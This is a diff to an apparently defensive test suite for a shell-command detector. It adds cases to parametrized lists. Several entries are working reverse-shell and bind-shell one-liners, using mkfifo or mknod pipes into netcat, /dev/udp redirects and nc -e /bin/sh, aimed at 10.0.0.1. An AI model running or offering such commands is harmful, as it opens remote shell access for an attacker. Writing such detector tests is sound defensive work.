@@ -514,6 +514,8 @@ async def test_destructive_shell_detected(text: str, patch_central_database):
         "mkfifo /tmp/s\n/bin/sh -i < /tmp/s 2>&1 | nc 10.0.0.1 4444 > /tmp/s",
         "mkfifo /tmp/f && cat /tmp/f | /bin/sh -i 2>&1 | nc 10.0.0.1 4242 > /tmp/f",
         "mkfifo /tmp/f && /bin/sh < /tmp/f | nc 10.0.0.1 4242",
+        "mknod /tmp/f p; /bin/bash 0</tmp/f | nc -l -p 8080 1>/tmp/f",
+        "mknod /tmp/f p; /bin/bash 0</tmp/f | nc 10.0.0.1 8080 1>/tmp/f",
         "sh -i >& /dev/udp/10.0.0.1/4444 0>&1",
         # netcat accepts options after the host and port, and ships as ncat and netcat too.
         "nc 10.0.0.1 4444 -e /bin/sh",
@@ -663,6 +665,7 @@ async def test_env_var_exfiltration_detected(text: str, patch_central_database):
         "nc -l 9000 | tar -x",
         "nc -l 9000 | shasum",
         "| nc | bash |",
+        "| nc -zv example.com 443 | PowerShell Test-NetConnection example.com -Port 443 |",
         # Letters attached to an option that takes an argument are that argument, not flags.
         "nc -xlocalhost:1080 example.com 80",
         "nc -X5 -xproxy.example:1080 example.com 80",
